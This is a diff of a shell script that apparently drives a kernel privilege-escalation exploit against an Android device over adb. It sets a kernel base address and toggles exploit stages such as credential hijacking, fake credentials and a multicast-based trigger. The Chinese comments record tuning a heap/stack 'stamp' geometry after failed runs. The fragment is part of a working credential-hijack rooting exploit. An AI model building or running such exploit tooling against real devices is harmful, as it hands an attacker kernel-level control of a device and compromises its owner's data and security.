@@ -10,7 +10,9 @@ LOG=tmp/root/credhack_attempts.log
 #   LM_WAITER（已证堵死写路径）、GU_SAMPLE（定向采样失败）、NO_EXIT / PARK_FOREVER / PARK_SPIN / HOLD
 #   （会抢在触发前自旋）、TRIG_N（另一条触发路径）、WTASK_ZERO、CRED/CRED_HEUR/CRED_NOTASK…）
 #   改为只保留经本机验证过的最小集合。
-BASE="G12_TEXT_BASE=0xffffff8008080000 G12_MCAST_OPT=43 G12_SSM_JOIN=1 G12_SSM_SRC=192.168.31.142 G12_TRIG_THREAD=1 G12_W_VERIFY=1 G12_CLEAN1=1 G12_HIJACK=1 G12_TASK_FROM_CUR=1"
+# ★A672a 回退：最小环境会改变 W 线程栈布局 ⇒ 盖章几何失配（实测三连 stamp-loss）。
+#   盖章几何与开关集强耦合，保留 stage7 的原始 ENVS，仅过滤已证有害的四个。
+BASE="$(grep -oP 'ENVS="\K[^"]+' tmp/root/stage7.sh | tr ' ' '\n' | grep -vE '^G12_(T2_DELAY|CREDHIJACK|OWNER_TASK|LM_WAITER)' | tr '\n' ' ')"
 E="$BASE G12_T2_DELAY=500 G12_LEAK_IN_W=1 G12_TASK_FROM_CUR=1 G12_FAKE_CRED_LOW=1 G12_LM_FAKE2=1 G12_TREE_ROOT=1 G12_COMM_SELF_CHECK=1 G12_MMAP_EV=1 G12_FV_LONG=1"
 wait_dev() { local i U; for i in $(seq 1 60); do adb connect $DEV >/dev/null 2>&1
   U=$(timeout 6 adb -s $DEV shell 'cut -d. -f1 /proc/uptime' 2>/dev/null|tr -d '\r')
